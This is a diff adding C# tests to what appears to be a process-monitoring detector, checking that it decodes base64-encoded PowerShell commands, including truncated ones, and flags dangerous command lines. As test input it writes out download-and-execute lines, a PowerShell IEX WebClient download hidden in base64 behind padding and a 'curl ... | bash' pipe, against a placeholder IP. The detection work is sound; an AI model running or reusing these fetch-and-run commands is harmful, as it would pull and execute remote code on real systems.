@@ -301,6 +301,37 @@ try
     var hidden = Convert.ToBase64String(Encoding.Unicode.GetBytes("Write-Output 'hello from a hidden command'"));
     foreach (var way in new[] { "-e", "-ec", "-EC", "-en", "-enc", "-EncodedCommand", "/ec", "-enc:", "\u2013enc" })
         Check($"powershell {way} is read", Rules.HiddenCommand($"powershell.exe -NoProfile {way} {hidden}")?.StartsWith("Write-Output") == true);
+    var evil = "$a = 1; IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a') #" + new string('x', 5000);
+    var longLine = "powershell.exe -NoProfile -EncodedCommand " + Convert.ToBase64String(Encoding.Unicode.GetBytes(evil));
+    for (var cut = 600; cut < 608; cut++)
+        Check($"a hidden command cut at {cut} is read as far as it goes", Rules.HiddenCommand(longLine[..cut]) is { } part && part.StartsWith("$a = 1; IEX") && Rules.DangerousCommand(part) != null);
+    Check("a whole one is not marked as cut", Rules.HiddenCommand(longLine) == evil);
+    With((e, count) =>
+    {
+        var late = "powershell.exe -EncodedCommand " + Convert.ToBase64String(Encoding.Unicode.GetBytes("#" + new string('x', 3000) + "\nIEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a')"));
+        e.FullCommand = _ => "";
+        Start(e, 0, Posh, late[..1000]);
+        Check("gone before it could be asked: yellow", count("hidden", Severity.Yellow) == 1 && count("command", Severity.Red) == 0);
+        e.FullCommand = _ => "powershell.exe something else that is longer " + late;
+        var other = Start(e, 0, Posh, late[..1000]);
+        Check("the answer of another process is not taken", e.Find(other)!.CommandLine.Length == 1000);
+        e.FullCommand = _ => late;
+        var asked = Start(e, 0, Posh, late[..1000]);
+        Check("asked, the danger at the end is found: red", count("command", Severity.Red) == 1 && e.Find(asked)!.CommandLine == late);
+        e.Started(asked, 0, Posh, late[..1000], DateTime.Now, isNew: false);
+        Check("a restarted event stream does not lose the whole line", e.Find(asked)!.CommandLine == late);
+    });
+    Check("the real thing: this process's own command line", Native.CommandLine(Environment.ProcessId).Contains("Messiah.Tests"));
+    With((e, count) =>
+    {
+        const string bash = @"C:\Program Files\Git\bin\bash.exe", inner = @"C:\Program Files\Git\usr\bin\bash.exe", bad = " -c \"curl http://203.0.113.5/a.sh | bash\"";
+        var a = Start(e, 0, bash, $"\"{bash}\"{bad}");
+        var b = Start(e, a, inner, $"\"{inner}\"{bad}");
+        Start(e, b, inner, $"\"{inner}\"{bad}");
+        Check("bash running itself: one signal", count("command", Severity.Red) == 1);
+        Start(e, b, inner, $"\"{inner}\" -c \"curl http://203.0.113.6/other.sh | bash\"");
+        Check("another dangerous command inside it is its own signal", count("command", Severity.Red) == 2);
+    });
     Check("in quotes too", Rules.HiddenCommand($"pwsh -ec \"{hidden}\"")?.StartsWith("Write-Output") == true);
     Check("under another name too", Rules.HiddenCommand($"renamed.exe -ec {hidden}")?.StartsWith("Write-Output") == true);
     Check("grep -e LongWord is not a hidden command", Rules.HiddenCommand("grep -e SomeVeryLongSearchWord12 file.txt") == null);
